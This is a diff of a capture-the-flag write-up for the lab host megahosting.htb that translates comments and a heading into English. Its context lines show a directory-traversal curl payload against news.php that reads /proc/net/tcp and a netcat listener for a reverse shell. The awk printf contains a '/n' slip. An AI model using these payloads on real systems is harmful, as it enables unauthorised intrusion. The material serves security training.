@@ -149,7 +149,7 @@ Access the vulnerable file `new.php` via a `?file` variable in the `statement` f
 ```bash
 curl -s -X GET "http://megahosting.htb/news.php?file=../../../../../../../proc/net/tcp" |
 awk 'NR>1 { 
-    # Toma el campo local_address
+    # Take the local_address field
     split($2, addr_port, ":");
     
     # Convert the address to IP format
@@ -160,10 +160,10 @@ awk 'NR>1 {
                  strtonum("0x" substr(hex_addr, 3, 2)), 
                  strtonum("0x" substr(hex_addr, 1, 2)));
 
-    # Convierte el puerto a decimal
+    # Convert the port to decimal
     port = strtonum("0x" addr_port[2]);
     
-    # Imprime el resultado en formato IP:Puerto
+    # Print the result in IP:Port format
     printf "%s:%d/n", ip, port;
 }'
 ```
@@ -238,7 +238,7 @@ nc -nlvp 443
 
 <figure><img src="../../../.gitbook/assets/image (2386).png" alt="" width="563"><figcaption></figcaption></figure>
 
-#### Traitement du Terminal
+#### Terminal Handling
 
 Once you have access to the Linux server, here are the commands to perform for terminal processing
 
